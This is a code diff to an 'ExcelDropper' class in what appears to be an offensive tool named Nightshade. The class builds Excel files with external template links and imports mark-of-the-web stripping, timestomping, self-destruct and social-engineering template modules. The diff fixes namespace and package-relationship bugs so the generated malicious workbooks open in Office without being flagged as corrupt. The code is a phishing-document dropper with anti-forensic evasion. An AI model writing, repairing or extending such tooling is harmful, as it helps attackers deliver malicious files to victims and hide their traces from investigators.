@@ -11,8 +11,8 @@ import tempfile
 from typing import Optional
 from lxml import etree
 
-from ..core.crypto import NightshadeCrypto
-from ..core.anti_forensics import MarkOfWebStripper, Timestomper, SelfDestruct
+from core.crypto import NightshadeCrypto
+from core.anti_forensics import MarkOfWebStripper, Timestomper, SelfDestruct
 from .templates import SocialEngineeringTemplates
 
 
@@ -35,7 +35,7 @@ class ExcelDropper:
         NS = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
         R = "http://schemas.openxmlformats.org/officeDocument/2006/relationships"
 
-        wb = etree.Element(f"{{{NS}}}workbook", nsmap={"": NS, "r": R})
+        wb = etree.Element(f"{{{NS}}}workbook", nsmap={None: NS, "r": R})
         etree.SubElement(wb, f"{{{NS}}}fileRecoveryPr", autoRecover="1", crashSave="1", dataRecovery="1")
         etree.SubElement(wb, f"{{{NS}}}workbookPr")
 
@@ -55,7 +55,7 @@ class ExcelDropper:
 
     def _build_rels_xml(self) -> bytes:
         R = "http://schemas.openxmlformats.org/package/2006/relationships"
-        rels = etree.Element(f"{{{R}}}Relationships", nsmap={"": R})
+        rels = etree.Element(f"{{{R}}}Relationships", nsmap={None: R})
         etree.SubElement(rels, f"{{{R}}}Relationship",
             Id="rId1",
             Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/worksheet",
@@ -66,10 +66,27 @@ class ExcelDropper:
             Target="../externalLinks/externalLink1.xml")
         return etree.tostring(rels, xml_declaration=True, encoding="UTF-8", standalone=True)
 
+    def _build_package_rels_xml(self) -> bytes:
+        """_rels/.rels — the package-level relationship graph.
+
+        A valid OOXML package must map the *officeDocument* relationship to
+        xl/workbook.xml here. Previously both this part and
+        xl/_rels/workbook.xml.rels were produced by _build_rels_xml(), so the
+        package advertised a worksheet at the root, which Office flags as
+        corrupt (F-11).
+        """
+        R = "http://schemas.openxmlformats.org/package/2006/relationships"
+        rels = etree.Element(f"{{{R}}}Relationships", nsmap={None: R})
+        etree.SubElement(rels, f"{{{R}}}Relationship",
+            Id="rId1",
+            Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument",
+            Target="xl/workbook.xml")
+        return etree.tostring(rels, xml_declaration=True, encoding="UTF-8", standalone=True)
+
     def _build_external_link_xml(self, template_url: str) -> bytes:
         NS = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
         R = "http://schemas.openxmlformats.org/officeDocument/2006/relationships"
-        ext_link = etree.Element(f"{{{NS}}}externalLink", nsmap={"": NS})
+        ext_link = etree.Element(f"{{{NS}}}externalLink", nsmap={None: NS})
         ext_book = etree.SubElement(ext_link, f"{{{NS}}}externalBook",
             name=template_url)
         ext_book.set(f"{{{R}}}id", "rId1")
@@ -79,8 +96,7 @@ class ExcelDropper:
         NS = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
         R = "http://schemas.openxmlformats.org/officeDocument/2006/relationships"
         worksheet = etree.Element(f"{{{NS}}}worksheet",
-            xmlns=f"{{{NS}}}worksheet",
-            nsmap={"": NS, "r": R})
+            nsmap={None: NS, "r": R})
 
         sheet_data = etree.SubElement(worksheet, f"{{{NS}}}sheetData")
 
@@ -133,7 +149,7 @@ class ExcelDropper:
 
     def _build_content_types_xml(self, include_vba: bool = False) -> bytes:
         NS = "http://schemas.openxmlformats.org/package/2006/content-types"
-        ct = etree.Element(f"{{{NS}}}Types", nsmap={"": NS})
+        ct = etree.Element(f"{{{NS}}}Types", nsmap={None: NS})
 
         for ext, typ in [
             ("rels", "application/vnd.openxmlformats-package.relationships+xml"),
@@ -185,7 +201,7 @@ class ExcelDropper:
                 f.write(self._build_content_types_xml())
 
             with open(os.path.join(tmpdir, "_rels/.rels"), "wb") as f:
-                f.write(self._build_rels_xml())
+                f.write(self._build_package_rels_xml())
 
             with open(os.path.join(tmpdir, "xl/workbook.xml"), "wb") as f:
                 f.write(self._build_workbook_xml())
